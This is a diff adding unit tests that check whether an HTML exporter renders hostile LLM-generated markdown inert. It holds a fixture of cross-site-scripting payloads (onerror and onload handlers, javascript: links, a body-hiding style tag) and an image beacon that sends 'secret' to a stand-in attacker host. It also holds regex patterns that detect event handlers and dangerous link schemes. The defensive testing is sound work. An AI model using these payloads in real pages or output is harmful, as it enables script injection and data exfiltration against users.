@@ -65,6 +65,22 @@ gantt
 Run `py -3.12 src/main.py` to start.
 """
 
+HOSTILE_BODY = """
+## Hostile content
+
+<img src=x onerror="alert(1)">
+
+<svg onload="alert(2)"></svg>
+
+<style>body { display: none; }</style>
+
+[click me](javascript:alert(3))
+
+![beacon](http://attacker.example/p?d=secret)
+
+<a href="javascript:alert(4)">raw link</a>
+"""
+
 MINIMAL_DIAGRAM = {
     "schema": 1,
     "title": "Flow One",
@@ -215,6 +231,43 @@ class HtmlExporterTests(unittest.TestCase):
         self.assertIn('data-skill="flowchart"', html)
         self.assertNotIn("yt-flowchart-preview", html)
         self.assertNotIn("yt-flowchart-json", html)
+
+    # -- hostile LLM output --------------------------------------------------
+    def test_hostile_summary_content_is_inert_in_the_exported_html(self):
+        header = SUMMARY_MD.split("---", 1)[0]
+        md = _write_summary(
+            self.root,
+            header + "\n---\n\n" + HOSTILE_BODY,
+            name="2026-12-07 - Hostile [Exhaustive].md",
+        )
+        result = html_exporter.export_markdown_to_html(md, output_root=self.output)
+        self.assertTrue(result.ok, result.message)
+        html = Path(result.path).read_text(encoding="utf-8")
+        self.assertNotIn("<img", html)
+        self.assertNotIn("attacker.example", html)
+        self.assertIsNone(
+            re.search(r"(?i)<[a-z][^>]*\bon[a-z]+\s*=", html), "live event handler"
+        )
+        self.assertIsNone(
+            re.search(r'(?i)href="\s*(?:javascript|vbscript|data):', html),
+            "dangerous link scheme",
+        )
+        # The payload stays readable as inert text instead of vanishing.
+        self.assertIn("&lt;img", html)
+        self.assertIn("&lt;svg", html)
+        self.assertIn("[image: beacon]", html)
+
+    def test_source_url_link_only_accepts_http_schemes(self):
+        header = SUMMARY_MD.replace(SOURCE_URL, "javascript:alert(1)").split("---", 1)[0]
+        md = _write_summary(
+            self.root,
+            header + "\n---\n\n## Body\n",
+            name="2026-12-07 - Bad URL [Exhaustive].md",
+        )
+        result = html_exporter.export_markdown_to_html(md, output_root=self.output)
+        self.assertTrue(result.ok, result.message)
+        html = Path(result.path).read_text(encoding="utf-8")
+        self.assertNotIn("javascript:alert", html)
 
     # -- reader ergonomics ---------------------------------------------------
     def test_reader_chrome_theme_tokens_and_print_stylesheet(self):
